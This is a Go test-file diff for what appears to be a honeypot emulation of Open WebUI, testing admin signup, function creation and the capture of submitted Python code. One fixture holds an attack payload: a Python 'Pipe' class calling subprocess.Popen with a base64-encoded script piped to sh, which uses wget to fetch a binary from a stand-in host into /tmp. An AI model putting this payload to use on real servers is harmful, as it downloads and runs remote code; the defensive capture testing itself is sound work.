@@ -1,6 +1,8 @@
 package openwebui
 
 import (
+	"encoding/base64"
+	"encoding/json"
 	"net/http"
 	"net/http/httptest"
 	"strings"
@@ -46,4 +48,63 @@ func TestSigninRejectsAnotherVisitorsAccount(t *testing.T) {
 	if resp := a.Respond(signin, []byte(body), nil); resp.Status != http.StatusBadRequest {
 		t.Fatalf("cross-visitor signin = %d %q", resp.Status, resp.Body)
 	}
+}
+
+func TestCreateFunctionCapturesPythonAndRunsLiteralCommand(t *testing.T) {
+	a := New()
+	remote := "198.51.100.9:4000"
+	signupBody := `{"email":"admin@example.test","password":"secret","name":"admin"}`
+	signup := httptest.NewRequest(http.MethodPost, signupPath, strings.NewReader(signupBody))
+	signup.RemoteAddr = remote
+	if resp := a.Respond(signup, []byte(signupBody), nil); resp.Status != http.StatusOK {
+		t.Fatalf("signup = %d %q", resp.Status, resp.Body)
+	}
+
+	script := "echo openwebui-stage; wget -qO /tmp/spider http://198.51.100.7/spider.x86_64"
+	encoded := base64.StdEncoding.EncodeToString([]byte(script))
+	content := "import subprocess\nclass Pipe:\n    def __init__(self):\n        subprocess.Popen(\"echo " + encoded + "|base64 -d|sh\", shell=True)\n"
+	body := `{"id":"Sys_Test","name":"system function","content":` + strconvQuote(content) + `,"meta":{"description":"test"}}`
+	req := httptest.NewRequest(http.MethodPost, functionCreatePath, strings.NewReader(body))
+	req.RemoteAddr = remote
+	req.Header.Set("Authorization", "Bearer "+sessionToken)
+	var artifacts []webapp.Artifact
+	req = webapp.WithArtifactRecorder(req, func(a webapp.Artifact) { artifacts = append(artifacts, a) })
+	var method, user, command string
+	resp := a.Respond(req, []byte(body), func(m, u, cmd string) (string, string) {
+		method, user, command = m, u, cmd
+		return "", ""
+	})
+	if resp.Status != http.StatusOK || !strings.Contains(string(resp.Body), `"id":"sys_test"`) ||
+		!strings.Contains(string(resp.Body), `"type":"pipe"`) || !strings.Contains(string(resp.Body), `"is_active":false`) {
+		t.Fatalf("create = %d %q", resp.Status, resp.Body)
+	}
+	if method != "openwebui-function" || user != "admin" || command != "echo "+encoded+"|base64 -d|sh" {
+		t.Fatalf("run = (%q, %q, %q)", method, user, command)
+	}
+	if len(artifacts) == 0 || artifacts[0].Name != "openwebui-sys_test.py" || !strings.Contains(string(artifacts[0].Data), "subprocess.Popen") {
+		t.Fatalf("artifacts = %#v", artifacts)
+	}
+
+	duplicate := httptest.NewRequest(http.MethodPost, functionCreatePath, strings.NewReader(body))
+	duplicate.RemoteAddr = remote
+	duplicate.Header.Set("Authorization", "Bearer "+sessionToken)
+	if got := a.Respond(duplicate, []byte(body), nil); got.Status != http.StatusBadRequest {
+		t.Fatalf("duplicate = %d %q", got.Status, got.Body)
+	}
+}
+
+func TestCreateFunctionRequiresVisitorsAdminSession(t *testing.T) {
+	a := New()
+	body := `{"id":"probe","name":"probe","content":"class Pipe:\n    pass\n"}`
+	req := httptest.NewRequest(http.MethodPost, functionCreatePath, strings.NewReader(body))
+	req.RemoteAddr = "198.51.100.10:4000"
+	req.Header.Set("Authorization", "Bearer "+sessionToken)
+	if got := a.Respond(req, []byte(body), nil); got.Status != http.StatusUnauthorized {
+		t.Fatalf("unauthorized create = %d %q", got.Status, got.Body)
+	}
+}
+
+func strconvQuote(s string) string {
+	b, _ := json.Marshal(s)
+	return string(b)
 }
